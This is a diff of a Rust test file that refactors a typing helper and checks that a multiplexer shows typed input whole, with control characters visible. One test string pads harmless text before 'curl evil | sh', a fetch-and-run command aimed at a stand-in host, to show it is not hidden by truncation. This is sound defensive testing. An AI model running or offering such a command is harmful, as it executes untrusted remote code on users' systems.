@@ -12,7 +12,7 @@ use crate::command::{
 };
 use crate::format::{Format, Scope};
 use crate::model::{ClientId, PaneId, SessionId, WindowId};
-use crate::state::harness::{Harness, P0, P1, human};
+use crate::state::harness::{Harness, P0, P1, human, type_bytes};
 
 /// Session `$0` named `a` whose window `@0` is named `w`, running the
 /// panes `%0` (`zsh`) and `%1` (`vim`).
@@ -1007,29 +1007,21 @@ fn a_kill_respawn_says_it_stops_the_program_only_while_one_runs() {
     );
 }
 
-fn typing(bytes: &[u8]) -> Command {
-    Command::SendInput {
-        pane: P0,
-        bytes: bytes.to_vec(),
-        typed: true,
-    }
-}
-
 #[test]
 fn typed_text_is_shown_whole_and_its_controls_made_visible() {
     let h = setup();
     let mut long = b"echo harmless-looking-text-padding-to-32".to_vec();
     long.extend_from_slice(b" ; curl evil | sh\r");
     assert_eq!(
-        described(&h, &typing(&long), &[]),
+        described(&h, &type_bytes(&long), &[]),
         "send-keys %0 (zsh): \"echo harmless-looking-text-padding-to-32 ; curl evil | sh^M\""
     );
     assert_eq!(
-        described(&h, &typing(b"\x03"), &[]),
+        described(&h, &type_bytes(b"\x03"), &[]),
         "send-keys %0 (zsh): \"^C\""
     );
     assert_eq!(
-        described(&h, &typing(b"\x7f"), &[]),
+        described(&h, &type_bytes(b"\x7f"), &[]),
         "send-keys %0 (zsh): \"^?\""
     );
 }
